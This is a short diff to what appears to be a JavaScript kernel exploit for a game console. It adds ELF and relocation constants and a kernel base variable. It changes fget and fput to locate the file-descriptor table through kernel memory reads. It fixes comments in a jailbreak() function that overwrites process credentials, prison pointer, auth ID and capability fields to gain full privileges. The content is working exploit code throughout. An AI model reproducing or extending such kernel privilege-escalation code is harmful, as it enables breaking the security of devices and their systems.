@@ -41,6 +41,10 @@ const CPU_WHICH_TID = 1;
 const CPU_LEVEL_WHICH = 3;
 const RTP_PRIO_REALTIME = 2;
 
+const ET_DYN = 3;
+const ET_EXEC = 2;
+const PT_LOAD = 1;
+const SHT_RELA = 4;
 const PROT_READ = 1;
 const PROT_WRITE = 2;
 const PROT_EXEC = 4;
@@ -48,6 +52,7 @@ const MAP_SHARED = 1;
 const MAP_PRIVATE = 2;
 const MAP_FIXED = 0x10;
 const MAP_ANONYMOUS = 0x1000;
+const R_X86_64_RELATIVE = 8;
 
 const SYSCORE_AUTHID = new BInt('0x4800000000000007');
 
@@ -58,6 +63,7 @@ let spray_rthdr0_len = undefined;
 let spray_rthdr0_addr = undefined;
 let leak_rthdr0_addr = undefined;
 
+let kernel_base = undefined;
 let fdt_ofiles = undefined;
 let allproc = undefined;
 
@@ -489,10 +495,18 @@ function kview(addr) {
 }
 
 function fget(fd) {
+  const p = pfind(fn.getpid.invoke());
+  const p_fd = kview(p).getBInt(0x48, true);
+  fdt_ofiles = kview(p_fd).getBInt(0, true).add(k_filedesc_fdt_ofiles);
+
   return kview(fdt_ofiles).getBInt(fd * k_filedesc_sizeof, true);
 }
 
 function fput(fd, fp) {
+  const p = pfind(fn.getpid.invoke());
+  const p_fd = kview(p).getBInt(0x48, true);
+  fdt_ofiles = kview(p_fd).getBInt(0, true).add(k_filedesc_fdt_ofiles);
+
   return kview(fdt_ofiles).getBInt(fd * k_filedesc_sizeof, fp, true);
 }
 
@@ -608,8 +622,8 @@ function jailbreak() {
   kview(p_ucred).setInt32(0x18, 0, true); // cr_svgid
   kview(p_ucred).setBInt(0x30, prison0, true); // cr_prison
   kview(p_ucred).setBInt(0x58, SYSCORE_AUTHID, true); // cr_sceAuthId
-  kview(p_ucred).setBInt(0x60, -1, true); // cr_sceCaps[1]
-  kview(p_ucred).setBInt(0x68, -1, true); // cr_sceCaps[0]
+  kview(p_ucred).setBInt(0x60, -1, true); // cr_sceCaps[0]
+  kview(p_ucred).setBInt(0x68, -1, true); // cr_sceCaps[1]
   kview(p_ucred).setUint8(0x83, 0x80); // cr_sceAttr[0]
 
   patch_proc(p, kp);
